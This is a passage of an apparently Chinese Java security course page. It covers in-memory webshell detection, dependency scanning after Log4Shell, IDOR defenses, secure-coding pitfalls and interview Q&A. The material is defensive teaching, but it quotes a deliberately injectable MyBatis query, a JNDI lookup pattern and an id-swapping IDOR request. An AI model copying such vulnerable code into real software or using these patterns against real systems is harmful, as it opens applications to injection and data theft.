+  <text x="450" y="26" text-anchor="middle" font-size="13" fill="#6b7683">内存马：滥用容器自身的扩展机制，只能靠基线对比识别</text>
+  <!-- request flow -->
+  <rect x="40" y="58" width="120" height="40" rx="6" fill="#e8f0fb" stroke="#1a5fb4" stroke-width="1.5"/>
+  <text x="100" y="83" text-anchor="middle" font-size="11" fill="#1a1d21">HTTP 请求</text>
+  <polygon points="160,72 160,84 178,78" fill="#6b7683"/>
+  <rect x="178" y="58" width="160" height="40" rx="6" fill="#fdeceb" stroke="#c62828" stroke-width="2"/>
+  <text x="258" y="76" text-anchor="middle" font-size="11" font-weight="700" fill="#c62828">Filter（最常见）</text>
+  <text x="258" y="92" text-anchor="middle" font-size="9.5" fill="#6b7683">请求必经</text>
+  <polygon points="338,72 338,84 356,78" fill="#6b7683"/>
+  <rect x="356" y="58" width="160" height="40" rx="6" fill="#fdf4e3" stroke="#9a6400" stroke-width="1.5"/>
+  <text x="436" y="76" text-anchor="middle" font-size="11" font-weight="700" fill="#9a6400">Servlet</text>
+  <text x="436" y="92" text-anchor="middle" font-size="9.5" fill="#6b7683">只对特定路径生效</text>
+  <polygon points="516,72 516,84 534,78" fill="#6b7683"/>
+  <rect x="534" y="58" width="160" height="40" rx="6" fill="#f2ecfb" stroke="#6a3fa0" stroke-width="1.5"/>
+  <text x="614" y="76" text-anchor="middle" font-size="11" font-weight="700" fill="#6a3fa0">Listener</text>
+  <text x="614" y="92" text-anchor="middle" font-size="9.5" fill="#6b7683">触发时机随事件</text>
+  <polygon points="694,72 694,84 712,78" fill="#6b7683"/>
+  <rect x="712" y="58" width="148" height="40" rx="6" fill="#f7f9fb" stroke="#d4dae1" stroke-width="1.5"/>
+  <text x="786" y="83" text-anchor="middle" font-size="11" fill="#3d454e">业务处理</text>
+  <!-- note -->
+  <rect x="40" y="118" width="820" height="30" rx="5" fill="#fdeceb" stroke="#f3c9c6" stroke-width="1"/>
+  <text x="450" y="138" text-anchor="middle" font-size="11" fill="#c62828">三个注入点都是 Tomcat 的合法扩展机制——存在性无法用"非法 API"识别</text>
+  <!-- detection 3 -->
+  <text x="450" y="178" text-anchor="middle" font-size="12" font-weight="700" fill="#3d454e">检测三板斧（与基线对比）</text>
+  <rect x="40" y="196" width="260" height="72" rx="8" fill="#e9f5ec" stroke="#1e7d3c" stroke-width="1.5"/>
+  <text x="170" y="222" text-anchor="middle" font-size="11.5" font-weight="700" fill="#1e7d3c">1 · 内存 diff</text>
+  <text x="170" y="244" text-anchor="middle" font-size="10" fill="#3d454e">jmap / heapdump 对比正常实例</text>
+  <text x="170" y="259" text-anchor="middle" font-size="10" fill="#3d454e">多出来的注册项就是嫌疑</text>
+  <rect x="320" y="196" width="260" height="72" rx="8" fill="#e9f5ec" stroke="#1e7d3c" stroke-width="1.5"/>
+  <text x="450" y="222" text-anchor="middle" font-size="11.5" font-weight="700" fill="#1e7d3c">2 · 流量特征</text>
+  <text x="450" y="244" text-anchor="middle" font-size="10" fill="#3d454e">常带固定请求头 / 参数当密钥</text>
+  <text x="450" y="259" text-anchor="middle" font-size="10" fill="#3d454e">抓包看异常 header</text>
+  <rect x="600" y="196" width="260" height="72" rx="8" fill="#e9f5ec" stroke="#1e7d3c" stroke-width="1.5"/>
+  <text x="730" y="222" text-anchor="middle" font-size="11.5" font-weight="700" fill="#1e7d3c">3 · 字节码来源</text>
+  <text x="730" y="244" text-anchor="middle" font-size="10" fill="#3d454e">getCodeSource() 为空或指向</text>
+  <text x="730" y="259" text-anchor="middle" font-size="10" fill="#3d454e">临时目录的类基本可定性</text>
+</svg>
+<figcaption><b>图 10</b> · 内存马三注入点与检测三板斧。Filter 是请求必经点所以最常见；检测本质是<b>与基线对比</b>（正常实例有哪些注册项），不是找非法 API。</figcaption>
+</figure>
+
+<p>- <strong>三个注入点</strong>：Tomcat 为例，如下表。</p>
+
+<table>
+<thead><tr><th>注入点</th><th>注册方式</th><th>特征</th></tr></thead>
+<tbody>
+<tr><td>Filter</td><td>向 <code>StandardContext.filterStart</code> 注册</td><td>请求必经，最常见</td></tr>
+<tr><td>Servlet</td><td>注册到 <code>mapper</code></td><td>只对特定路径生效</td></tr>
+<tr><td>Listener</td><td>加进 <code>ApplicationContext</code></td><td>触发时机随事件</td></tr>
+</tbody>
+</table>
+
+<p><strong>原理解析</strong>：内存马本质是"滥用容器自身的扩展机制"——Filter 本来就是给开发者的合法扩展点。所以它的存在性无法用"非法 API"识别，只能靠<strong>与基线对比</strong>（正常实例有哪些注册项）和<strong>行为约束</strong>（容器进程禁止动态注册、启动后只读）。</p>
+<h2><span class="n">L10</span>依赖漏洞与 SCA 治理</h2>
+
+<p>现代应用 80% 以上的代码在依赖里。<strong>Log4Shell 的教训不是 log4j2 写错了 lookup，而是"每个传递依赖都携带自己的攻击面"</strong>。</p>
+
+<figure>
+<svg viewBox="0 0 900 300" xmlns="http://www.w3.org/2000/svg" role="img">
+  <text x="450" y="26" text-anchor="middle" font-size="13" fill="#6b7683">依赖爆炸半径与 SCA 三步：20 × 5 ≈ 100 个组件，每个都带解析能力</text>
+  <!-- left: multiplication -->
+  <text x="250" y="62" text-anchor="middle" font-size="12" font-weight="700" fill="#3d454e">爆炸半径的账</text>
+  <rect x="50" y="84" width="110" height="52" rx="6" fill="#e8f0fb" stroke="#1a5fb4" stroke-width="1.5"/>
+  <text x="105" y="106" text-anchor="middle" font-size="11" fill="#1a1d21">直接依赖</text>
+  <text x="105" y="124" text-anchor="middle" font-size="12" font-weight="700" fill="#1a5fb4">20 个</text>
+  <text x="174" y="116" text-anchor="middle" font-size="16" font-weight="700" fill="#6b7683">×</text>
+  <rect x="196" y="84" width="110" height="52" rx="6" fill="#fdf4e3" stroke="#9a6400" stroke-width="1.5"/>
+  <text x="251" y="106" text-anchor="middle" font-size="11" fill="#1a1d21">传递依赖</text>
+  <text x="251" y="124" text-anchor="middle" font-size="12" font-weight="700" fill="#9a6400">每个 ×5</text>
+  <text x="320" y="116" text-anchor="middle" font-size="16" font-weight="700" fill="#6b7683">=</text>
+  <rect x="336" y="84" width="110" height="52" rx="6" fill="#fdeceb" stroke="#c62828" stroke-width="1.5"/>
+  <text x="391" y="106" text-anchor="middle" font-size="11" fill="#1a1d21">有效攻击面</text>
+  <text x="391" y="124" text-anchor="middle" font-size="12" font-weight="700" fill="#c62828">≈100 个</text>
+  <text x="50" y="170" font-size="10.5" fill="#3d454e">组件的解析能力（XML / EL / JNDI / 反序列化）都是潜在通道</text>
+  <text x="50" y="192" font-size="10.5" fill="#3d454e">修复量 = 每条依赖路径都要升级到安全版本</text>
+  <text x="50" y="214" font-size="10.5" fill="#c62828">A→B→log4j 与 C→log4j 是两条路径，两次升级</text>
+  <rect x="50" y="234" width="396" height="30" rx="5" fill="#f7f9fb" stroke="#d4dae1" stroke-width="1"/>
+  <text x="248" y="254" text-anchor="middle" font-size="10.5" font-weight="700" fill="#1a1d21">"我们没用 log4j"式翻车 = 只看了直接依赖</text>
+  <!-- right: SCA 3 steps -->
+  <text x="675" y="62" text-anchor="middle" font-size="12" font-weight="700" fill="#3d454e">SCA 三步（Software Composition Analysis）</text>
+  <rect x="500" y="80" width="350" height="50" rx="6" fill="#e8f0fb" stroke="#1a5fb4" stroke-width="1.5"/>
+  <text x="520" y="101" font-size="11.5" font-weight="700" fill="#1a5fb4">1 · 资产清点</text>
+  <text x="520" y="119" font-size="10" fill="#3d454e">mvn dependency:tree / SBOM（CycloneDX · SPDX）</text>
+  <polygon points="512,130 528,130 520,142" fill="#6b7683"/>
+  <rect x="520" y="142" width="330" height="50" rx="6" fill="#fdf4e3" stroke="#9a6400" stroke-width="1.5"/>
+  <text x="540" y="163" font-size="11.5" font-weight="700" fill="#9a6400">2 · 漏洞比对</text>
+  <text x="540" y="181" font-size="10" fill="#3d454e">对 NVD / OSV，标 CVE 与影响版本区间</text>
+  <polygon points="532,192 548,192 540,204" fill="#6b7683"/>
+  <rect x="540" y="204" width="310" height="50" rx="6" fill="#e9f5ec" stroke="#1e7d3c" stroke-width="1.5"/>
+  <text x="560" y="225" font-size="11.5" font-weight="700" fill="#1e7d3c">3 · 修复优先级</text>
+  <text x="560" y="243" font-size="10" fill="#3d454e">可利用性 × 触发条件 × 爆炸半径</text>
+  <text x="540" y="284" font-size="10.5" fill="#c62828">fix 版本不一定是"最新"，经常是"最老的安全分支"</text>
+</svg>
+<figcaption><b>图 11</b> · 依赖爆炸半径与 SCA 三步。有效攻击面 ≈ 直接 × 传递（20×5≈100），修复要按<b>每条路径</b>升级；优先级由可利用性 × 触发条件 × 爆炸半径三因子决定。</figcaption>
+</figure>
+
+<p>- <strong>数形结合</strong>：依赖爆炸半径的账，如下。</p>
+
+<ul>
+  <li>直接依赖 20 个，每个平均再带 5 个传递依赖 → 有效依赖面约 <strong>100 个组件</strong>。</li>
+  <li>组件的解析能力（XML / EL / JNDI / 反序列化）都是潜在通道。</li>
+  <li>一次 Log4Shell 类漏洞的修复量 = 每条依赖路径都要升级到安全版本（A→B→log4j 与 C→log4j 是两条路）。</li>
+</ul>
+
+<p>- <strong>三个常见坑</strong>：</p>
+
+<ul>
+  <li><strong>只扫直接依赖</strong>：漏掉传递依赖是绝大多数"我们没用 log4j"式翻车的原因。</li>
+  <li><strong>升级不看兼容</strong>：log4j 2.16→2.17 在某些版本组合下改变行为，灰度验证比一键全升重要。</li>
+  <li><strong>修完不回归</strong>：缓存里的旧包（私服、镜像层）会让修复无效，部署清单要连镜像层一起核对。</li>
+</ul>
+
+<h2><span class="n">L11</span>越权与 IDOR</h2>
+
+<p>33 期讲了认证，即你是谁；本期补权限，即你能动谁的。<strong>越权 = 认证通过但授权缺失</strong>，分两种：</p>
+
+<ul>
+  <li><strong>水平越权</strong>：用户 A 改个 <code>id</code> 就能读/写用户 B 的数据（IDOR，Insecure Direct Object Reference）。</li>
+  <li><strong>垂直越权</strong>：普通用户调管理员接口。</li>
+</ul>
+
+<figure>
+<svg viewBox="0 0 900 280" xmlns="http://www.w3.org/2000/svg" role="img">
+  <text x="450" y="26" text-anchor="middle" font-size="13" fill="#6b7683">IDOR：5000 万用户里随机猜一个 id 命中他人数据是必然事件</text>
+  <!-- flow -->
+  <rect x="40" y="58" width="160" height="52" rx="6" fill="#e8f0fb" stroke="#1a5fb4" stroke-width="1.5"/>
+  <text x="120" y="80" text-anchor="middle" font-size="11.5" font-weight="700" fill="#1a5fb4">用户 A（已登录）</text>
+  <text x="120" y="98" text-anchor="middle" font-size="10" fill="#3d454e">会话主体 id=1001</text>
+  <polygon points="200,78 200,90 218,84" fill="#6b7683"/>
+  <rect x="218" y="58" width="180" height="52" rx="6" fill="#fdf4e3" stroke="#9a6400" stroke-width="1.5"/>
+  <text x="308" y="80" text-anchor="middle" font-size="11" font-weight="700" fill="#9a6400">GET /order?id=1002</text>
+  <text x="308" y="98" text-anchor="middle" font-size="10" fill="#3d454e">把 id 改成别人的</text>
+  <polygon points="398,78 398,90 416,84" fill="#6b7683"/>
+  <rect x="416" y="58" width="180" height="52" rx="6" fill="#fdeceb" stroke="#c62828" stroke-width="1.5"/>
+  <text x="506" y="80" text-anchor="middle" font-size="11" font-weight="700" fill="#c62828">服务端只判已登录</text>
+  <text x="506" y="98" text-anchor="middle" font-size="10" fill="#3d454e">未校验资源归属</text>
+  <polygon points="596,78 596,90 614,84" fill="#6b7683"/>
+  <rect x="614" y="58" width="180" height="52" rx="6" fill="#fdeceb" stroke="#c62828" stroke-width="2"/>
+  <text x="704" y="80" text-anchor="middle" font-size="11.5" font-weight="700" fill="#c62828">返回 B 的数据</text>
+  <text x="704" y="98" text-anchor="middle" font-size="10" fill="#3d454e">IDOR 成立</text>
+  <!-- note -->
+  <rect x="40" y="126" width="820" height="28" rx="5" fill="#fdeceb" stroke="#f3c9c6" stroke-width="1"/>
+  <text x="450" y="145" text-anchor="middle" font-size="11" fill="#c62828">外部 SRC 报告里 IDOR 长期占前三——不是"小概率撞上"，是必然事件</text>
+  <!-- 4 questions -->
+  <text x="450" y="184" text-anchor="middle" font-size="12" font-weight="700" fill="#3d454e">每个接口四问（与 33 期网关边界接缝）</text>
+  <rect x="40" y="200" width="195" height="58" rx="7" fill="#e9f5ec" stroke="#1e7d3c" stroke-width="1.5"/>
+  <text x="137" y="222" text-anchor="middle" font-size="11" font-weight="700" fill="#1e7d3c">1 · 对象属于谁？</text>
+  <text x="137" y="242" text-anchor="middle" font-size="9.5" fill="#3d454e">主体从会话取，不信参数 userId</text>
+  <rect x="255" y="200" width="195" height="58" rx="7" fill="#e9f5ec" stroke="#1e7d3c" stroke-width="1.5"/>
+  <text x="352" y="222" text-anchor="middle" font-size="11" font-weight="700" fill="#1e7d3c">2 · 有权动它吗？</text>
+  <text x="352" y="242" text-anchor="middle" font-size="9.5" fill="#3d454e">资源级鉴权，不是只判已登录</text>
+  <rect x="470" y="200" width="195" height="58" rx="7" fill="#e9f5ec" stroke="#1e7d3c" stroke-width="1.5"/>
+  <text x="567" y="222" text-anchor="middle" font-size="11" font-weight="700" fill="#1e7d3c">3 · 校验操作原子吗？</text>
+  <text x="567" y="242" text-anchor="middle" font-size="9.5" fill="#3d454e">两步之间的 TOCTOU 也要防</text>
+  <rect x="685" y="200" width="175" height="58" rx="7" fill="#e9f5ec" stroke="#1e7d3c" stroke-width="1.5"/>
+  <text x="772" y="222" text-anchor="middle" font-size="11" font-weight="700" fill="#1e7d3c">4 · 网关够不够？</text>
+  <text x="772" y="242" text-anchor="middle" font-size="9.5" fill="#3d454e">归属必须在服务层判</text>
+</svg>
+<figcaption><b>图 12</b> · IDOR 攻击链与防御四问。网关只能做粗粒度（登录/角色），<b>资源归属必须在服务层判</b>——这是与 33 期认证授权的接缝。</figcaption>
+</figure>
+
+<p><strong>防御是每个接口四问</strong>：与 33 期的网关边界接缝，如下。</p>
+
+<ol>
+  <li><strong>这个对象属于谁</strong>？从会话/Token 取主体，不信任请求参数里的 <code>userId</code>。</li>
+  <li><strong>当前主体有权动它吗</strong>？资源级鉴权（不是只判"已登录"）。</li>
+  <li><strong>校验和操作原子吗</strong>？先查权限再查数据两步之间的 TOCTOU 也要防。</li>
+  <li><strong>网关鉴权够不够</strong>？网关只能做粗粒度（登录/角色），资源归属必须在服务层。</li>
+</ol>
+
+<p><strong>数形结合</strong>：5000 万用户的系统里，随机猜一个 id 命中他人数据的概率 ≈ 100%——IDOR 不是"小概率撞上"，是"必然事件"。安全界的经验数字：外部 SRC 报告里 IDOR 长期占前三。</p>
+
+<h2><span class="n">L12</span>安全编码七坑（速查）</h2>
+
+<table>
+<thead><tr><th>#</th><th>坑</th><th>后果</th><th>一行正解</th></tr></thead>
+<tbody>
+<tr><td>1</td><td>SQL 字符串拼接</td><td>注入</td><td><code>PreparedStatement</code> + <code>?</code></td></tr>
+<tr><td>2</td><td><code>${}</code> 拼 ORDER BY</td><td>注入</td><td>白名单字段</td></tr>
+<tr><td>3</td><td>反序列化不可信流</td><td>RCE</td><td>不反序列化 / JEP 290 白名单</td></tr>
+<tr><td>4</td><td>autoType / defaultTyping 开启</td><td>RCE</td><td>关掉，用显式类型</td></tr>
+<tr><td>5</td><td>输出不编码</td><td>XSS</td><td>按输出位置选编码</td></tr>
+<tr><td>6</td><td>写操作无 CSRF Token</td><td>CSRF</td><td>Token + SameSite</td></tr>
+<tr><td>7</td><td>参数当身份用</td><td>越权</td><td>主体从会话取 + 资源级鉴权</td></tr>
+</tbody>
+</table>
+
+<p>- <strong>加密四小坑</strong>：附赠。硬编码密钥、ECB 模式同明文同密文、<code>Random</code> 代替 <code>SecureRandom</code> 种子可预测、MD5/SHA-1 存密码要换 bcrypt 或 Argon2。</p>
+<h2><span class="n">L13</span>数字速查</h2>
+
+<table>
+<thead><tr><th>数字</th><th>含义</th></tr></thead>
+<tbody>
+<tr><td>3 / 0 / 4</td><td>拼接泄露 3 行 / 预编译 0 行 / 二次注入改写 4 行（实测）</td></tr>
+<tr><td>75 字节</td><td>2 字段普通类的序列化流长度（实测）</td></tr>
+<tr><td><code>ac ed 00 05</code></td><td>序列化流魔数 + 版本（实测）</td></tr>
+<tr><td>2.0-beta9 ~ 2.14.1</td><td>Log4Shell 影响版本区间</td></tr>
+<tr><td>2.15 / 2.16 / 2.17</td><td>log4j2 三步修复（禁 lookup → 移除 → 默认关）</td></tr>
+<tr><td>1.2.25 / 1.2.68</td><td>fastjson 关 autoType 默认值 / safeMode</td></tr>
+<tr><td>JDK 9 / 17</td><td>JEP 290 过滤器 / JEP 415 上下文过滤器</td></tr>
+<tr><td>8u191</td><td>JDK 8 默认关闭 <code>trustURLCodebase</code></td></tr>
+<tr><td>~100</td><td>20 直接依赖 × 5 传递的典型有效依赖面</td></tr>
+<tr><td>前三</td><td>IDOR 在外部 SRC 漏洞报告中的长期排名</td></tr>
+</tbody>
+</table>
+
+<h2><span class="n">L14</span>十四条问答</h2>
+
+<div class="qa"><div class="q">PreparedStatement 为什么能防注入？</div><div class="a">它把 SQL 模板与数据分两条通道发送（协议级参数绑定），数据永不参与语法解析，语法树在绑定前已定型。</div></div>
+
+<div class="qa"><div class="q">预编译能防 ORDER BY 注入吗？</div><div class="a">不能。<code>ORDER BY ?</code> 会被当作常量排序（优化器直接消掉）。字段名是语法不是数据，必须白名单。</div></div>
+
+<div class="qa"><div class="q">二次注入是什么？</div><div class="a">数据被安全存储（参数绑定），后续被取出拼进 SQL 时爆发。存储安全不等于使用安全，取出后仍须参数化。</div></div>
+
+<div class="qa"><div class="q">反序列化为什么能 RCE？</div><div class="a"><code>readObject</code> 等钩子在还原时被自动回调，HashMap 又会调 key 的 <code>hashCode/equals</code>，链式调用最终可达 <code>Runtime.exec</code>，所有环节都是 classpath 中已有的合法方法。</div></div>
+
+<div class="qa"><div class="q">黑名单过滤反序列化类为什么不可靠？</div><div class="a">gadget 可替换（新库、新类、新链），黑名单永远滞后于新发现；白名单只放行业务必需类，是结构性防御。</div></div>
+
+<div class="qa"><div class="q">JEP 290 解决了什么？</div><div class="a">在类加载前按序列化过滤器（类/数组深度/引用数）拒绝非法类，实测非白名单类直接 <code>REJECTED</code>。JDK 17 的 JEP 415 支持按上下文（哪个流）配置不同过滤器。</div></div>
+
+<div class="qa"><div class="q">log4j2 的 JNDI 注入根因？</div><div class="a">日志框架把日志内容交给 lookup 解析器，<code>${jndi:...}</code> 触发远程查找与类加载——数据进了语法层。修复是层层剥离 lookup 能力 + JDK 限制远程 codebase。</div></div>
+
+<div class="qa"><div class="q">fastjson 的 autoType 为什么危险？</div><div class="a"><code>@type</code> 让攻击者指定任意类反序列化，等于把利用链入口递过去。safeMode 直接关闭该能力。</div></div>
+
+<div class="qa"><div class="q">XSS 过滤关键字为什么没用？</div><div class="a">与黑名单同构：大小写、事件属性、伪协议、编码变形无穷多。必须按输出位置做上下文编码 + CSP。</div></div>
+
+<div class="qa"><div class="q">CSRF 与越权的区别？</div><div class="a">CSRF：身份真、意愿假，防来源（Token/SameSite）；越权：意愿真、身份不够，防权限（资源级鉴权）。</div></div>
+
+<div class="qa"><div class="q">SSRF 怎么防？</div><div class="a">协议白名单（仅 http/https）+ 解析后 IP 网段校验（防 DNS rebinding），敏感网段（云元数据、内网）硬拦截。</div></div>
+
+<div class="qa"><div class="q">内存马怎么查？</div><div class="a">heapdump 对比注册项、流量特征、<code>getCodeSource()</code> 校验类来源。本质是与基线比对，不是找非法 API。</div></div>
+
+<div class="qa"><div class="q">SCA 为什么必须扫传递依赖？</div><div class="a">有效攻击面 ≈ 直接 × 传递（实测口径 20×5≈100），Log4Shell 式翻车都源于"只看直接依赖"。</div></div>
+
+<div class="qa"><div class="q">安全编码的第一原则？</div><div class="a"><strong>让数据永远不进语法层</strong>。SQL 参数绑定、XSS 上下文编码、反序列化白名单、CSRF Token——全都是这一个原则的具体化。</div></div>
+
+<h2><span class="n">L15</span>三道模拟面试题（四档对照）</h2>
+
+<div class="mt">
+  <div class="qh"><span>模拟题 1</span>给你一段 <code>SELECT * FROM user WHERE name = '${name}'</code> 的 MyBatis 代码，说说风险和改法。</div>
+  <div class="lv l1"><span class="lb">不及格</span>说"有风险"，但说不出 <code>${}</code> 与 <code>#{}</code> 的区别。</div>
+  <div class="lv l2"><span class="lb">及格</span><code>${}</code> 是字符串替换会注入，改成 <code>#{}</code> 走参数绑定。</div>
+  <div class="lv l3"><span class="lb">良好</span>补二次注入——存进库的恶意数据取出后拼接同样会爆发；改法是读路径也参数化。</div>
+  <div class="lv l4"><span class="lb">优秀</span>按三要素答（入口=请求参数、通道=SQL 解析器、汇聚点=execute），指出 <code>${}</code> 的合法场景（ORDER BY/表名）必须白名单，并反问"项目里 nativeQuery 和存储过程也要一起审"。</div>
+</div>
+
+<div class="mt">
+  <div class="qh"><span>模拟题 2</span>线上发现一个接口会反序列化用户上传的字节流，你怎么评估风险并加固？</div>
+  <div class="lv l1"><span class="lb">不及格</span>只说"升级 JDK"。</div>
+  <div class="lv l2"><span class="lb">及格</span>危险方法 readObject 链可致 RCE，应加白名单过滤。</div>
+  <div class="lv l3"><span class="lb">良好</span>分层答——短期 JEP 290/<code>ObjectInputFilter</code> 白名单 + 流量侧拦可疑流（魔数 <code>ac ed</code>）；中期改 JSON/Protobuf；长期把反序列化进程隔离（无外网低权限）。</div>
+  <div class="lv l4"><span class="lb">优秀</span>先问数据流全貌（谁写这个流、谁读、classpath 有什么），评估可利用性；指出黑名单不可靠、fastjson autoType 同类问题；给出可观测方案（过滤器命中打点）与灰度节奏。</div>
+</div>
+
+<div class="mt">
+  <div class="qh"><span>模拟题 3</span>公司被扫出 Log4Shell 类依赖漏洞，你作为负责人怎么组织修复？</div>
+  <div class="lv l1"><span class="lb">不及格</span>"把 log4j 升级到 2.17 就完了。"</div>
+  <div class="lv l2"><span class="lb">及格</span>扫全部依赖树找 log4j 版本，升级到安全版本。</div>
+  <div class="lv l3"><span class="lb">良好</span>SCA 三步（SBOM 清点 → CVE 比对 → 按爆炸半径排序），注意传递依赖多路径升级、私服缓存清掉、灰度验证。</div>
+  <div class="lv l4"><span class="lb">优秀</span>加临时缓解（<code>log4j2.formatMsgNoLookups=true</code> / WAF 拦 JNDI 特征）争取修复窗口；按 可利用性 × 触发条件 × 爆炸半径 排优先级；镜像层一起核对；修完回归 + 建立 SCA 常态化（每次构建扫）。</div>
+</div>
+
+<h2><span class="n">L16</span>38 期地图（安全与前序接缝）</h2>
+
+<figure>
+<svg viewBox="0 0 900 320" xmlns="http://www.w3.org/2000/svg" role="img">
+  <text x="450" y="26" text-anchor="middle" font-size="13" fill="#6b7683">全 38 期知识地图：四个板块 · 本期落在"质量与安全"带</text>
+  <!-- band 1 -->
+  <rect x="36" y="56" width="828" height="40" rx="6" fill="#e8f0fb" stroke="#bcd4f2" stroke-width="1"/>
+  <text x="46" y="81" font-size="11" font-weight="700" fill="#1a5fb4">语言与运行时</text>
+  <rect x="150" y="63" width="44" height="26" rx="4" fill="#fff" stroke="#1a5fb4" stroke-width="1.2"/>
+  <text x="172" y="81" text-anchor="middle" font-size="11" fill="#1a5fb4">01</text>
+  <rect x="202" y="63" width="44" height="26" rx="4" fill="#fff" stroke="#1a5fb4" stroke-width="1.2"/>
+  <text x="224" y="81" text-anchor="middle" font-size="11" fill="#1a5fb4">02</text>
+  <rect x="254" y="63" width="44" height="26" rx="4" fill="#fff" stroke="#1a5fb4" stroke-width="1.2"/>
+  <text x="276" y="81" text-anchor="middle" font-size="11" fill="#1a5fb4">03</text>
+  <rect x="306" y="63" width="44" height="26" rx="4" fill="#fff" stroke="#1a5fb4" stroke-width="1.2"/>
+  <text x="328" y="81" text-anchor="middle" font-size="11" fill="#1a5fb4">13</text>
+  <rect x="358" y="63" width="44" height="26" rx="4" fill="#fff" stroke="#1a5fb4" stroke-width="1.2"/>
+  <text x="380" y="81" text-anchor="middle" font-size="11" fill="#1a5fb4">14</text>
+  <rect x="410" y="63" width="44" height="26" rx="4" fill="#fff" stroke="#1a5fb4" stroke-width="1.2"/>
+  <text x="432" y="81" text-anchor="middle" font-size="11" fill="#1a5fb4">19</text>
+  <rect x="462" y="63" width="44" height="26" rx="4" fill="#fff" stroke="#1a5fb4" stroke-width="1.2"/>
+  <text x="484" y="81" text-anchor="middle" font-size="11" fill="#1a5fb4">20</text>
+  <rect x="514" y="63" width="44" height="26" rx="4" fill="#fff" stroke="#1a5fb4" stroke-width="1.2"/>
+  <text x="536" y="81" text-anchor="middle" font-size="11" fill="#1a5fb4">21</text>
+  <rect x="566" y="63" width="44" height="26" rx="4" fill="#fff" stroke="#1a5fb4" stroke-width="1.2"/>
+  <text x="588" y="81" text-anchor="middle" font-size="11" fill="#1a5fb4">22</text>
+  <rect x="618" y="63" width="44" height="26" rx="4" fill="#fff" stroke="#1a5fb4" stroke-width="1.2"/>
+  <text x="640" y="81" text-anchor="middle" font-size="11" fill="#1a5fb4">23</text>
+  <!-- band 2 -->
+  <rect x="36" y="110" width="828" height="40" rx="6" fill="#e9f5ec" stroke="#c2e2cc" stroke-width="1"/>
+  <text x="46" y="135" font-size="11" font-weight="700" fill="#1e7d3c">框架与存储</text>
+  <rect x="150" y="117" width="44" height="26" rx="4" fill="#fff" stroke="#1e7d3c" stroke-width="1.2"/>
+  <text x="172" y="135" text-anchor="middle" font-size="11" fill="#1e7d3c">04</text>
+  <rect x="202" y="117" width="44" height="26" rx="4" fill="#fff" stroke="#1e7d3c" stroke-width="1.2"/>
+  <text x="224" y="135" text-anchor="middle" font-size="11" fill="#1e7d3c">05</text>
+  <rect x="254" y="117" width="44" height="26" rx="4" fill="#fff" stroke="#1e7d3c" stroke-width="1.2"/>
+  <text x="276" y="135" text-anchor="middle" font-size="11" fill="#1e7d3c">06</text>
+  <rect x="306" y="117" width="44" height="26" rx="4" fill="#fff" stroke="#1e7d3c" stroke-width="1.2"/>
+  <text x="328" y="135" text-anchor="middle" font-size="11" fill="#1e7d3c">15</text>
+  <rect x="358" y="117" width="44" height="26" rx="4" fill="#fff" stroke="#1e7d3c" stroke-width="1.2"/>
+  <text x="380" y="135" text-anchor="middle" font-size="11" fill="#1e7d3c">24</text>
+  <rect x="410" y="117" width="44" height="26" rx="4" fill="#fff" stroke="#1e7d3c" stroke-width="1.2"/>
+  <text x="432" y="135" text-anchor="middle" font-size="11" fill="#1e7d3c">25</text>
+  <!-- band 3 -->
+  <rect x="36" y="164" width="828" height="40" rx="6" fill="#fdf4e3" stroke="#efd9ab" stroke-width="1"/>
+  <text x="46" y="189" font-size="11" font-weight="700" fill="#9a6400">分布式与治理</text>
+  <rect x="150" y="171" width="44" height="26" rx="4" fill="#fff" stroke="#9a6400" stroke-width="1.2"/>
+  <text x="172" y="189" text-anchor="middle" font-size="11" fill="#9a6400">07</text>
+  <rect x="202" y="171" width="44" height="26" rx="4" fill="#fff" stroke="#9a6400" stroke-width="1.2"/>
+  <text x="224" y="189" text-anchor="middle" font-size="11" fill="#9a6400">08</text>
+  <rect x="254" y="171" width="44" height="26" rx="4" fill="#fff" stroke="#9a6400" stroke-width="1.2"/>
+  <text x="276" y="189" text-anchor="middle" font-size="11" fill="#9a6400">10</text>
+  <rect x="306" y="171" width="44" height="26" rx="4" fill="#fff" stroke="#9a6400" stroke-width="1.2"/>
+  <text x="328" y="189" text-anchor="middle" font-size="11" fill="#9a6400">16</text>
+  <rect x="358" y="171" width="44" height="26" rx="4" fill="#fff" stroke="#9a6400" stroke-width="1.2"/>
+  <text x="380" y="189" text-anchor="middle" font-size="11" fill="#9a6400">17</text>
+  <rect x="410" y="171" width="44" height="26" rx="4" fill="#fff" stroke="#9a6400" stroke-width="1.2"/>
+  <text x="432" y="189" text-anchor="middle" font-size="11" fill="#9a6400">18</text>
+  <rect x="462" y="171" width="44" height="26" rx="4" fill="#fff" stroke="#9a6400" stroke-width="1.2"/>
+  <text x="484" y="189" text-anchor="middle" font-size="11" fill="#9a6400">29</text>
+  <rect x="514" y="171" width="44" height="26" rx="4" fill="#fff" stroke="#9a6400" stroke-width="1.2"/>
+  <text x="536" y="189" text-anchor="middle" font-size="11" fill="#9a6400">30</text>
+  <rect x="566" y="171" width="44" height="26" rx="4" fill="#fff" stroke="#9a6400" stroke-width="1.2"/>
+  <text x="588" y="189" text-anchor="middle" font-size="11" fill="#9a6400">31</text>
+  <rect x="618" y="171" width="44" height="26" rx="4" fill="#fff" stroke="#9a6400" stroke-width="1.2"/>
+  <text x="640" y="189" text-anchor="middle" font-size="11" fill="#9a6400">34</text>
+  <rect x="670" y="171" width="44" height="26" rx="4" fill="#fff" stroke="#9a6400" stroke-width="1.2"/>
+  <text x="692" y="189" text-anchor="middle" font-size="11" fill="#9a6400">35</text>
+  <rect x="722" y="171" width="44" height="26" rx="4" fill="#fff" stroke="#9a6400" stroke-width="1.2"/>
+  <text x="744" y="189" text-anchor="middle" font-size="11" fill="#9a6400">36</text>
+  <!-- band 4 -->
+  <rect x="36" y="218" width="828" height="40" rx="6" fill="#fdeceb" stroke="#f3c9c6" stroke-width="1"/>
+  <text x="46" y="243" font-size="11" font-weight="700" fill="#c62828">质量与安全</text>
+  <rect x="150" y="225" width="44" height="26" rx="4" fill="#fff" stroke="#c62828" stroke-width="1.2"/>
+  <text x="172" y="243" text-anchor="middle" font-size="11" fill="#c62828">09</text>
+  <rect x="202" y="225" width="44" height="26" rx="4" fill="#fff" stroke="#c62828" stroke-width="1.2"/>
+  <text x="224" y="243" text-anchor="middle" font-size="11" fill="#c62828">11</text>
+  <rect x="254" y="225" width="44" height="26" rx="4" fill="#fff" stroke="#c62828" stroke-width="1.2"/>
+  <text x="276" y="243" text-anchor="middle" font-size="11" fill="#c62828">12</text>
+  <rect x="306" y="225" width="44" height="26" rx="4" fill="#fff" stroke="#c62828" stroke-width="1.2"/>
